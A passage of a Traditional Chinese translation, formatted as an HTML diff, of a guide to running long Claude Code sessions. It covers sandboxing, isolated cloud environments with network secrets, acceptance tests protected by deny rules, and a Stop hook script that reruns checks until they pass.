+<li>現在你可以加上這些設定，你 shell 裡的每個令牌（token）各一行，並為你 export 它們的檔案加上一條 Read 規則。如果你用的是 Linux 或 WSL2，得先<a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2">安裝 <code>bubblewrap</code> 和 <code>socat</code></a>。原生 Windows 沒有沙箱（sandbox），所以在那裡可以跳過這一步。</li>
+<li>然後在新的工作階段（session）裡讓 Claude 執行你的測試和建置（build），這樣你馬上就能看到哪裡壞掉。如果有東西因為不能再讀取你的機密（secret）而失敗，請 Claude 為它設定假的值。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>如果有你總是需要的主機，可以把它們加到 <code>sandbox.network.allowedDomains</code>。如果你不想讓分類器（classifier）允許任何其他主機，也可以在你自己的設定檔裡把 <code>sandbox.network.strictAllowlist</code> 設成 <code>true</code>。</li>
+<li>有些工具就是無法在裡面執行，你可以把那些加到 <code>sandbox.excludedCommands</code>。不過它們會在沙箱（sandbox）外執行，所以你絕對不想把測試執行器（test runner），或像 <code>"docker *"</code> 這種範圍很廣的東西放進那個清單。</li>
+<li>資料庫在裡面比較麻煩，所以那些測試放在雲端執行比較容易。<a href="https://code.claude.com/docs/en/sandbox-troubleshooting">文件</a>涵蓋了 Docker、<code>gh</code> 和 localhost。</li>
+</ul>
+
+<h2 id="run-long-sessions-in-the-cloud">在雲端執行長時間的工作階段<span class="en">Run long sessions in the cloud</span></h2>
+
+<p>沙箱（sandbox）只涵蓋 Claude 執行的 shell 指令，以及那些指令啟動的東西。Claude 自己的檔案工具、你的 MCP 伺服器和你的 hook 都在沙箱（sandbox）之外執行，所以你工作階段（session）的其餘部分仍然在你自己的機器上運行，連同那台機器上的一切。</p>
+
+<p>理想情況下，你會希望整件事在一個一開始就沒有那些東西的地方執行。那就是<a href="https://code.claude.com/docs/en/claude-code-on-the-web">雲端工作階段（cloud session）</a>，它讓你在一台專屬的機器上執行 Claude，並使用你儲存庫（repo）的一份全新副本。它也會在你闔上筆電後繼續執行，對於這些一跑就是好幾個小時的工作階段（session），這絕對是你想要的。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/477f6c95eb0d.webp" width="1600" height="831" alt="動畫關鍵畫面拼圖：沙箱只涵蓋 Claude 執行的指令；雲端工作階段是一整台獨立的機器，上面沒有你的 .env、SSH 金鑰和 GitHub 權杖，筆電闔上也繼續執行"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：The sandbox only covers the commands that Claude runs＝沙箱（sandbox）只涵蓋 Claude 執行的指令；Your machine＝你的機器；In the sandbox＝在沙箱（sandbox）裡；Bash npm test and its child processes＝Bash npm test 及其子行程；Not in the sandbox＝不在沙箱（sandbox）裡；A cloud session is a whole machine of its own＝雲端工作階段（cloud session）是一整台自己的機器；a fresh copy of your repo＝你儲存庫（repo）的一份全新副本；and your keys and token aren't on it＝而你的金鑰和權杖不在上面；Not on it＝不在上面；It keeps going with your laptop closed＝你闔上筆電，它仍會繼續。</figcaption></figure>
+
+<p>這樣就自動解決了 env 檔的問題，因為它不在 git 裡（只要你從沒提交過它！），你的 SSH 金鑰也一樣不在。</p>
+
+<p>Claude 仍然可以推送你的程式碼，但預設情況下，你的 GitHub 權杖（token）也不在上面。它只會在請求離開那台機器之後才被加上去。</p>
+
+<p>如果它需要一把應用程式介面金鑰（API key）（Claude API 的除外），你可以把那把金鑰加成網路機密（network secret），這樣 Claude 就能使用它，卻看不到金鑰本身。而且預設情況下，網路存取只限於套件庫（package registry）和 GitHub 之類的地方，所以你必須明確地把網域加進你的環境，Claude 才能連到其他主機。</p>
+
+<p><strong>了解更多（Learn more）：</strong>你可以進一步閱讀<a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">雲端工作階段（cloud session）如何被隔離</a>。如果你比較想用容器或自己的虛擬機，也可以<a href="https://code.claude.com/docs/en/sandbox-environments">比較這些選項</a>。</p>
+
+<h3 id="set-up-your-environment">設定你的環境<span class="en">Set up your environment</span></h3>
+
+<p>那台機器上有什麼、它能連到哪裡，取決於你的<a href="https://code.claude.com/docs/en/cloud-environments">雲端環境（cloud environment）</a>。你一開始會有一個預設的環境，但最好每個專案各做一個。通常你只要請 Claude 幫你設定就好（本節最後有一個相關的提示詞（prompt））。但核准的人是你，所以最好知道四個重要的設定：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>設定（Setting）</th><th>放什麼（What goes in there）</th></tr></thead><tbody>
+<tr><td>網路存取（Network access）</td><td>它能連到的主機：<strong>None</strong>（無）、<strong>Limited</strong>（受限）或 <strong>Full</strong>（完整）。Limited 是預設值。只要勾選了 <strong>Allow package managers</strong>（允許套件管理工具），它就會允許一份內建清單（從套件庫和 GitHub 到 AWS），再加上你在 <strong>Allowed domains</strong>（允許的網域）下加入的任何東西</td></tr>
+<tr><td>設定腳本（Setup script）</td><td>機器上還沒有的工具。它會在 Claude 開始之前執行，結果會被快取</td></tr>
+<tr><td>環境變數（Environment variables）</td><td>設定和測試用的值。Claude 可以讀取這些，所以不要放真正的機密（secret）</td></tr>
+<tr><td>網路機密（Network secrets）</td><td>應用程式介面金鑰（API key）。金鑰會在請求離開那台機器之後才被加上去，所以 Claude 可以使用它，卻看不到金鑰本身</td></tr>
+</tbody></table></div>
+
+<p><strong>請留意（Keep in mind）：</strong>Claude 可以幫你設定環境。如果你比較想自己來，前往 <a href="https://claude.ai/code">claude.ai/code</a>，點訊息框下方的第一個按鈕，然後選擇 <strong>New environment</strong>（新增環境）。</p>
+
+<p>那台機器一律執行 Ubuntu（除非你自行架設），而且已經有常見的程式語言、Docker、Postgres、Redis 和 Chrome，所以你常常不需要太多東西。但如果你有一個帶資料庫和預備環境（staging）API 的應用程式，你的環境可能長這樣：</p>
+
+<div class="code">
+<p class="code-lab">環境設定（英文原文）</p>
+<pre><code># Network access: Limited, with Allow package managers checked
+# Allowed domains
+*.staging.example.com
+
+# Setup script
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+# Environment variables
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# Network secret
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（只翻註解與說明文字）</p>
+<pre><code># 網路存取：Limited（受限），並勾選 Allow package managers（允許套件管理工具）
+# 允許的網域
+*.staging.example.com
+
+# 設定腳本
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+# 環境變數
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# 網路機密
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             你的預備環境金鑰</code></pre>
+</div>
+
+<h3 id="start-a-session">啟動工作階段<span class="en">Start a session</span></h3>
+
+<p>在瀏覽器裡，你在訊息框下方選擇環境、儲存庫（repo）和分支（branch），把模式設為 <strong>Auto</strong>，然後送出你的提示詞（prompt）。從終端機的話，你執行一次 <code>/remote-env</code> 來選擇環境，之後就只要一個指令：</p>
+
+<div class="code">
+<p class="code-lab">指令（英文原文）</p>
+<pre><code>claude --cloud "Fix the failing test in src/auth/auth.test.ts"</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>claude --cloud "修好 src/auth/auth.test.ts 裡失敗的測試"</code></pre>
+</div>
+
+<p>這會從 GitHub 複製你目前所在的分支（branch），所以要先推送。如果那個分支（branch）不在 GitHub 上，工作階段（session）還是會啟動，只是不是從你的分支（branch）開始，所以你的 hook 和規則可能會缺少。</p>
+
+<p>確認模式顯示為 Auto，然後你就可以闔上筆電了！你可以在 claude.ai/code 或行動版 app 上追蹤進度。完成後，你在那裡打開差異（diff）、留下留言，然後點 <strong>Create PR</strong>（建立 PR）。</p>
+
+<p><strong>試試看（Try it）：</strong>如果你少了筆電上的某些東西，這裡有<a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">哪些東西真的會帶過去</a>。你也可以請 Claude 執行 <code>check-tools</code>，看看安裝了什麼。</p>
+
+<h3 id="limit-what-can-leave-the-machine">限制能離開那台機器的東西<span class="en">Limit what can leave the machine</span></h3>
+
+<p>所以有了雲端工作階段（cloud session），就算闔上筆電，我們也能執行這些長時間的工作階段（session）。那台機器是用完即丟的，但離開它的東西不是，例如它推送的一個提交（commit），或它透過連接器（connector）送出的一則訊息。</p>
+
+<p>自動模式（auto mode）仍然會擋下強制推送（force push）或提交（commit）裡的機密（secret）這類東西，我們的拒絕規則（deny rule）也會跟著儲存庫（repo）一起過去，但還有三件事你會想限制：</p>
+
+<ul>
+<li>給你的金鑰盡可能最小的權限範圍（scope），因為 Claude 可以用一把金鑰做那把金鑰允許的任何事。</li>
+<li>在開始真正的任務之前，先<a href="#run-the-same-ci-on-every-pr">保護你的預設分支（default branch）</a>，因為對 GitHub 來說，推送的仍然是你。</li>
+<li>如果是私有程式碼，取消勾選 <strong>Allow package managers</strong>（允許套件管理工具），只列出你需要的網域（你的套件庫也要列），因為任何人都能上傳東西到<a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains">預設清單</a>上的某些主機。</li>
+</ul>
+
+<p><strong>請留意（Keep in mind）：</strong>你的 <code>~/.claude/settings.json</code> 留在你的筆電上，所以雲端工作階段（cloud session）不知道你告訴過自動模式（auto mode）要信任什麼。如果 Claude 需要儲存庫（repo）以外的東西，就直接在提示詞（prompt）裡說，例如「把這個推送到 acme/deploy」。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>前往 <a href="https://claude.ai/code">claude.ai/code</a>，連接 GitHub，並在你的儲存庫（repo）上安裝 Claude GitHub App。</li>
+<li>在交給它真正的任務之前，先啟動一個只設定環境的工作階段（session）。Claude 會顯示要你核准的內容，而你的金鑰會填在表單裡，所以它看不到。</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>為這個儲存庫設定一個雲端環境。安裝相依套件（dependencies），並照原樣執行測試，不要更改、模擬（mock）或跳過任何東西，因為失敗會告訴我們缺了什麼。
+然後加上需要的東西：只有我們真正會用到的主機、設定腳本要用的指令、填入測試值的環境變數，以及每個需要真正金鑰的 API 各自一個網路機密（network secret）。把你自己得安裝或啟動的任何東西都包含進去。如果你沒辦法從這裡更改環境，就改給我清單。</code></pre>
+</div>
+
+<ol start="3">
+<li>讀一讀你核准的內容，尤其是主機。如果 Claude 改給你一份清單，就自己建立一個環境並把它加進去。</li>
+<li>在新的工作階段（session）裡再執行一次測試，直到得到和你筆電上一樣的結果。並關掉它不需要的連接器（connector）。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>這需要 Pro、Max、Ultra、Team 或 Enterprise 方案（在 Enterprise 上，要看你的席位（seat））。它不能搭配應用程式介面金鑰（API key）、雲端供應商、零資料保留（Zero Data Retention）或客戶自管加密金鑰（customer-managed encryption keys）使用；若涉及 HIPAA，你的組織得先完成設定。<a href="https://code.claude.com/docs/en/self-hosted-environments">自行架設的環境（Self-hosted environments）</a>（測試版（beta））的運作方式有些不同。</li>
+<li>GitHub、你的連接器（connector）（在你自己的環境中）、Anthropic API（供 Claude Code 自己的請求使用），以及你的<a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">網路機密（network secret）</a>上的主機，即使設為 None 也永遠可以連到。</li>
+<li>如果設定腳本失敗，從網頁、桌面版或行動版 app 啟動的工作階段（session）仍會照樣啟動，只是沒有安裝失敗的那些東西，所以第一次要檢查輸出。從 CLI 或 Slack 啟動則可能啟動失敗。另外，只有在執行時間少於大約五分鐘時，它才會被快取。</li>
+<li>在任何方案上，你都可以把機密（secret）加到你自己的環境。在 Team 和 Enterprise 上，如果你不是 Owner（擁有者），會看到較精簡的表單（一個主機，不能用萬用字元）。只有 Owner（擁有者）能把它們加到共用環境。</li>
+<li>像 Postgres 這樣的服務在工作階段（session）啟動時還沒有在執行，所以稍後我們會在 <code>scripts/check.sh</code> 裡啟動它們。</li>
+<li>如果你的儲存庫（repo）上沒有 GitHub App，<code>claude --cloud</code> 會改為上傳你本機的儲存庫（repo），包括已追蹤檔案中尚未提交（commit）的變更。</li>
+<li>你的拒絕規則（deny rule）和 hook 只會在工作階段（session）只有一個儲存庫（repo）時跟著過去。它們也不涵蓋內建的 GitHub 工具，所以真正能阻止合併的是你的分支規則（branch rules）。</li>
+</ul>
+
+<h2 id="add-checks-claude-has-to-pass">加入 Claude 必須通過的檢查<span class="en">Add checks Claude has to pass</span></h2>
+
+<p><strong>第 3 部分，共 4 部分：檢查（Part 3 of 4: Checking）</strong></p>
+
+<p>除了安全之外，我們也需要確保 Claude 真的在做對的事。在迴圈中（in the loop）的好處是，我們知道工作做得好，因為我們看過每一個變更。但如果 Claude 在背景工作好幾個小時，我們就不再有這個保證，而我們也不會在最後去讀每一個檔案。</p>
+
+<p>假設我們請它把我們的驗證（auth）移到新的 API。Claude 非常擅長理解我們要什麼，但一路上它仍然得做很多小決定。所以用完全相同的提示詞（prompt），某一次執行可能把它移過去了，卻把舊的 API 留在裡面。另一次可能移過去了，但只處理新的登入。再一次可能移過去了，卻把所有人都登出了。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/e202686e607c.webp" width="1600" height="816" alt="動畫關鍵畫面拼圖：同一個提示詞可能有不同結果；沿途加上三道檢查後，把所有人登出的做法會在第一道檢查失敗，改走另一條路，再逐一通過檢查"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：The same prompt can end up in a few different places＝同一個提示詞（prompt）可能落在幾個不同的結果；Move auth over to the new API＝把驗證（auth）移到新的 API；leaves the old API in＝把舊的 API 留著；only moves new logins＝只處理新的登入；logs everyone out＝把所有人登出；so we give Claude checks that pass or fail＝所以我們給 Claude 會判定通過或不通過的檢查；If it would log everyone out, it doesn't get past the first one＝如果它會把所有人登出，就過不了第一道；acceptance tests＝驗收測試（acceptance tests）；full suite＝完整測試套件（full suite）；typecheck＝型別檢查（typecheck）；and it has to pass all of them to get to the goal＝而且它必須全部通過才能到達目標；finds another way＝找到另一條路。</figcaption></figure>
+
+<p>這些結果看起來都合理，所以在沿途加上會判定通過或不通過的檢查，例如測試、建置（build）或截圖，真的很有幫助。會把所有人登出的那次執行，會在第一道檢查失敗，只好另找方法。</p>
+
+<h3 id="write-the-tests-first">先寫測試<span class="en">Write the tests first</span></h3>
+
+<p>在 Claude 改動任何程式碼之前，我們可以請它把「完成」的定義寫成驗收測試（acceptance tests），這些測試會像使用者一樣檢查結果（例如，確認搬移之後大家仍然保持登入）。我們確實要記得審查這些測試，但審查它們比最後審查整個變更簡短得多。</p>
+
+<p>你選擇哪一種測試確實有影響，因為單元測試（unit tests）可能全部通過，功能卻是壞的。Addy 剛寫過<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">哪些測試比較難被矇混</a>：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>測試（Test）</th><th>作用（What it does）</th></tr></thead><tbody>
+<tr><td>端到端測試（End-to-end）</td><td>走完一個真實的流程</td></tr>
+<tr><td>屬性測試（Property）</td><td>產生大量輸入，試著打破某個必須永遠成立的條件</td></tr>
+<tr><td>差異測試（Differential）</td><td>把同樣的輸入分別送給舊程式碼和新程式碼，比較回傳的結果，很適合像我們這樣的遷移（migration）</td></tr>
+</tbody></table></div>
+
+<h3 id="let-claude-run-your-app">讓 Claude 執行你的應用程式<span class="en">Let Claude run your app</span></h3>
+
+<p>除了測試之外，你也會希望 Claude 啟動你的應用程式，並像使用者一樣實際操作一遍。如果你把那些步驟寫進一個叫 <code>verify</code> 的 skill，Claude Code 就會提醒 Claude 在提交（commit）之前照著做。</p>
+
+<p><strong>試試看（Try it）：</strong>在你下一次變更之後執行 <code>/verify</code>。它<a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">不需要任何設定就能用</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>先從測試開始。這一步在你自己的機器上做，因為你會想馬上審查它們。你告訴它哪些地方可能出錯，例如使用者被登出，效果就越好。</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>我們要 [要做的變更，以及原因]。在我們改動任何程式碼之前，先寫出能告訴我們何時完成的測試，並把它們放在 [資料夾]。
+聚焦在那些看起來沒問題、實際上卻錯了的情況，例如 [你擔心的事]。從外部測試真實的流程，這樣任何好的解法都能通過。在行為必須保持不變的地方，把產生的輸入跑過現在的程式碼，並存下結果，之後用來比對。
+我會讀每一個測試，所以數量保持精簡。告訴我哪些測試今天會失敗、為什麼，然後停下來，讓我審查它們。</code></pre>
+</div>
+
+<ol start="2">
+<li>等你滿意之後，把它們提交（commit）。然後在你的 <code>deny</code> 清單加上像 <code>Edit(/tests/acceptance/**)</code> 這樣的 Edit 規則，這樣 Claude 就不能直接改測試來讓它們通過。</li>
+<li>讓 Claude 寫 <code>verify</code> skill，每個儲存庫（repo）做一次（如果還沒有，內建的 <code>/verify</code> 也會建立一個）：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Write a skill at .claude/skills/verify/SKILL.md that explains how to check a change by really running this project, the way someone would use it. Include the exact commands to install it, start it and get test data in. It has to work in a cloud session, so from a fresh clone, without a screen and with test data only.
+For every change, it should go through the part that changed, try something that should fail, and show the output or a screenshot.
+Follow it yourself in a fresh clone and fix the steps that don't work. If something in the project is slow or flaky, tell me about it.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>在 .claude/skills/verify/SKILL.md 寫一個 skill，說明如何透過真正執行這個專案、像使用者一樣使用它，來檢查一個變更。寫進安裝它、啟動它和匯入測試資料的確切指令。它必須能在雲端工作階段（cloud session）裡運作，也就是從全新的複製（clone）開始、沒有螢幕，而且只用測試資料。
+對於每個變更，它應該實際操作被改動的部分，試一個應該會失敗的操作，並展示輸出或截圖。
+你自己在全新的複製（clone）裡照著做一遍，修正行不通的步驟。如果專案裡有什麼很慢或不穩定（flaky），告訴我。</code></pre>
+</div>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>你的沙箱（sandbox）設定不會跟著到雲端工作階段（cloud session），所以在那裡，腳本仍然可能改動那些測試。因此在合併之前，對那個資料夾和你的提交（commit）執行 <code>git diff</code>，之後再把那條規則拿掉。</li>
+<li><code>verify</code> 仍然只是一個指令，所以 Claude 可能跳過它。</li>
+</ul>
+
+<h2 id="run-your-checks-in-a-hook">在 hook 中執行你的檢查<span class="en">Run your checks in a hook</span></h2>
+
+<p>現在我們有了測試，也有了試用應用程式的方法，但只有在 Claude 說它完成之前真的執行了它們，這些才有用。最簡單的要求方式是寫在提示詞（prompt）裡：你說明完成是什麼樣子，並請它把實際的輸出給你看，因為你當時不在場，沒看到。你也可以設定一個 <a href="https://code.claude.com/docs/en/goal"><code>/goal</code></a>，然後每個回合（turn）結束後，都會有一個模型檢查 Claude 是否達成了。</p>
+
+<p>但同樣地，下提示詞（prompt）並不保證模型會照做，而且在長時間的工作階段（session）裡，你的指令可能在一次壓縮（compaction）之後就遺失了。所以對於<em>必須</em>執行的檢查，你會想用 <a href="https://code.claude.com/docs/en/hooks">hook</a>，它們就是 Claude Code 在特定時間點執行的腳本。這方面它們給你很大的掌控權，因為由你決定它們何時執行、檢查什麼。例如，你可以設定一個 hook，在 Claude 每次編輯檔案時執行你的 linter，或設定一個 hook，在它想停下來時執行你的測試。</p>
+
+<p>如果那些測試失敗，Claude 會看到還有什麼壞掉，然後回去修正。</p>
+
+<p><strong>了解更多（Learn more）：</strong>文件<a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running">比較了 <code>/goal</code> 和 Stop hook</a>，也說明如何<a href="https://code.claude.com/docs/en/goal#write-an-effective-condition">寫出好的條件</a>。</p>
+
+<p>下面這個放在你儲存庫（repo）的 <code>.claude/settings.json</code> 裡，每次 Claude 想停下來時都會執行一個腳本：</p>
+
+<div class="code">
+<p class="code-lab">設定檔（英文原文）</p>
+<pre><code>{
+  "hooks": {
+    "Stop": [{
+      "hooks": [{
+        "type": "command",
+        "command": "bash",
+        "args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]
+      }]
+    }]
+  }
+}</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（內容為設定或指令，無說明文字，原樣保留）</p>
+<pre><code>{
+  "hooks": {
+    "Stop": [{
+      "hooks": [{
+        "type": "command",
+        "command": "bash",
+        "args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]
+      }]
+    }]
+  }
+}</code></pre>
+</div>
+
+<p>那個腳本的結束代碼（exit code）決定接下來會發生什麼：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>結束代碼（Exit code）</th><th>會發生什麼（What happens）</th></tr></thead><tbody>
+<tr><td>0</td><td>你的檢查通過了，所以 Claude 可以停下來</td></tr>
+<tr><td>2</td><td>你的檢查失敗了。Claude 還不能停，所以它會讀取 stderr 上的內容，然後再試一次</td></tr>
+<tr><td>1 或其他任何值</td><td>Claude Code 會假設是 hook 本身壞了，而不是你的檢查。你會收到錯誤通知，而 Claude 就直接結束，不會再試</td></tr>
+</tbody></table></div>
+
+<p>測試失敗時，常常會以 1 結束，但因為 Claude Code 把那當成 hook 壞掉，Claude 就會直接結束。所以你得自己把它轉成結束代碼（exit code）2，並把輸出送到 stderr，這樣 Claude 才能看到哪裡失敗了：</p>
+
+<div class="code">
+<p class="code-lab">腳本（英文原文）</p>
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# If the tests fail, show Claude why and send it back
+npm test &gt;&amp;2 || { echo "Tests failed"; exit 2; }</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（只翻註解與輸出文字）</p>
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# 如果測試失敗，讓 Claude 看到原因，並把它送回去
+npm test &gt;&amp;2 || { echo "測試失敗"; exit 2; }</code></pre>
+</div>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/b6f8f558a1a5.webp" width="1600" height="848" alt="動畫關鍵畫面拼圖：Stop hook 裡測試失敗時，結束代碼 1 會讓 Claude 直接結束；結束代碼 2 會讓 Claude 拿到輸出並繼續工作，直到測試通過"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：Claude thinks it's done, but a test fails＝Claude 以為做完了，但有個測試失敗；your tests, in a Stop hook＝你的測試，放在 Stop hook 裡；done＝完成；With exit 1, it just carries on and finishes anyway＝結束代碼（exit code）為 1 時，它就繼續往下，照樣結束；still failing＝仍然失敗；With exit 2, it gets the output and goes back＝結束代碼（exit code）為 2 時，它會拿到輸出並回去；Claude gets the output and keeps working＝Claude 拿到輸出並繼續工作；and it only finishes once the tests pass＝而且要等測試通過才會結束。</figcaption></figure>
+
+<p>對於長時間的工作階段（session），你大概會想檢查不只是測試而已。你可以直接照抄下面這個，並把你自己的測試、建置（build）或 lint 指令放進 <code>scripts/check.sh</code>。</p>
+
+<div class="code">
+<p class="code-lab">腳本（英文原文）</p>
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# They don't, so send Claude back
+echo "Checks failed"
+exit 2</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（只翻註解與輸出文字）</p>
+<pre><code>#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# 只在雲端工作階段執行
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# 你的檢查通過了，所以 Claude 可以停下來
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# 沒通過，所以把 Claude 送回去
+echo "檢查失敗"
+exit 2</code></pre>
+</div>
+
+<p>這只會在雲端工作階段（cloud session）裡執行檢查，因為 hook 在沙箱（sandbox）之外執行。在你自己的機器上，你的測試又可能碰到所有東西。</p>
+
+<p>為了確保一個永遠不可能通過的檢查，不會讓工作階段（session）忙上非常久，你可以請 Claude 讓腳本在嘗試三次後放棄（<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">我們團隊也是這樣做</a>）。不過這也表示，失敗的程式碼仍然可能通過這個 hook，所以合併之前，總是值得再執行一次你的檢查。</p>
+
+<p><strong>試試看（Try it）：</strong>執行 <code>/hooks</code>，看看 Claude Code 有沒有載入它。如果它的行為不如預期，先用 <code>claude --debug</code> 並<a href="https://code.claude.com/docs/en/hooks#debug-hooks">閱讀日誌（log）</a>。這裡有<a href="https://code.claude.com/docs/en/hooks-guide">更多範例</a>。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>讓 Claude 寫你的 <code>scripts/check.sh</code>。Claude 每次結束回合（turn）都會執行它，所以要保持快速。</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Write scripts/check.sh with the checks that have to pass before a PR, including the tests in [folder]. Look at our CI and README for the commands.
+It runs on Ubuntu, in cloud sessions and in CI, from a fresh clone. So install dependencies and start services, but only when that's needed. Run every check, end with a short list of what failed, and exit with an error if anything did.
+It runs often, so leave out what takes more than [two minutes] and tell me what you left for CI.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>寫一個 scripts/check.sh，放入合併請求（PR）之前必須通過的檢查，包括 [資料夾] 裡的測試。到我們的持續整合（CI）和 README 找要用的指令。
+它會在 Ubuntu 上、在雲端工作階段（cloud session）和持續整合（CI）裡，從全新的複製（clone）執行。所以要安裝相依套件（dependencies）並啟動服務，但只在需要時才做。執行每一項檢查，最後列出簡短的失敗清單，只要有任何一項失敗，就以錯誤結束。
+它會常常執行，所以把超過 [兩分鐘] 的檢查排除，並告訴我你留給持續整合（CI）的有哪些。</code></pre>
+</div>
+
+<ol start="2">
+<li>把 hook 和 <code>on-stop.sh</code> 複製進你的儲存庫（repo），並把 <code>Edit(/.claude/hooks/**)</code>、<code>Edit(/.claude/settings*.json)</code> 和 <code>Edit(/scripts/check.sh)</code> 加到你的 <code>deny</code> 清單。</li>
+<li>在 <code>prompt.txt</code> 寫下你的提示詞（prompt），說明完成是什麼樣子：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>[What needs to happen, why, and what's out of scope.]
+You're done when scripts/check.sh passes, including the tests in [folder]. Those tests check the work, so solve the real problem and not just the cases they cover.
+I won't be around, so make the small decisions yourself and commit as you go. If you can't reach something you need or a test looks wrong, push what you have and tell me what's blocking you.
+Open a PR with how you tested it and the output, the decisions you made, the risk, and how to revert it. Leave the merge to me.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>[需要完成什麼、為什麼，以及哪些不在範圍內。]
+當 scripts/check.sh 通過時，包括 [資料夾] 裡的測試，你就完成了。那些測試是用來檢查工作的，所以要解決真正的問題，而不只是它們涵蓋的情況。
+我不會在旁邊，所以小決定你自己做，並邊做邊提交（commit）。如果你連不到需要的東西，或某個測試看起來有問題，就推送你目前的成果，並告訴我是什麼卡住了你。
+開一個合併請求（PR），寫明你如何測試以及輸出、你做了哪些決定、風險，以及如何還原。合併留給我。</code></pre>
+</div>
+
+<ol start="4">
+<li>現在你可以提交（commit）所有東西，推送到一個新的分支（branch），然後執行 <code>claude --cloud "$(cat prompt.txt)"</code>。第一次值得故意弄壞一個測試，這樣你就能看到 hook 把 Claude 送回去。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>記得保留最後那個 <code>echo</code>。如果 stdout 是空的，而 stderr 顯示「no such file」（找不到檔案），你的測試也可能印出這句話，Claude Code 就會以為腳本本身不見了。</li>
+<li>hook 在十分鐘後會被取消，然後 Claude 就可以直接停下來。所以如果你的檢查需要更久，可以在 <code>args</code> 旁邊加上以秒為單位的 <code>timeout</code>，或把慢的檢查移到持續整合（CI）。</li>
+</ul>
+
